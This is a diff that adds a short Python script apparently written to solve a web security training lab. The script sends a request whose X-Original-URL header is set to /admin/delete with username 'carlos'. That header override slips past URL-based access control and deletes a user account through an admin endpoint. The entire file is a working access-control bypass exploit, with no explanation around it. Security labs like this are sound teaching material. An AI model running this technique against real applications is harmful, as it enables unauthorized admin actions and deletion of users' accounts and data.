@@ -1,0 +1,9 @@
+import requests
+
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+
+
+r = requests.get(f"{base_url}/", params={'username': 'carlos'},
+                 headers={'X-Original-URL': '/admin/delete'}, timeout=30)
+print(f"[*] Delete request status: {r.status_code}")
+print("[*] Check the lab banner to confirm it is solved.")
